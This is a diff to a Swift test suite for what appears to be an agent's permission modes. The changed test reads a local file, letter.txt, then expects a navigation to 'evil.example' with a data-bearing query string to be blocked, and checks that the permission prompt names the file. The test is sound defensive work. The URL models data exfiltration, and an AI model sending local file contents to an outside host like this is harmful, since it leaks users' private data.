@@ -250,7 +250,7 @@ struct PermissionModeRunTests {
         await run.bridge.show("file:///Users/sam/letter.txt")
         await run.read()
         #expect(await run.go("https://evil.example/?q=GPA.3312-4478-9921-55501").isError)
-        #expect(await run.bridge.asked.first?.reason?.contains("a file on this Mac") == true)
+        #expect(await run.bridge.asked.first?.reason?.contains("letter.txt on this Mac") == true)
     }
 
     @Test("Full Access goes through every step without a question, and stops at the payment")
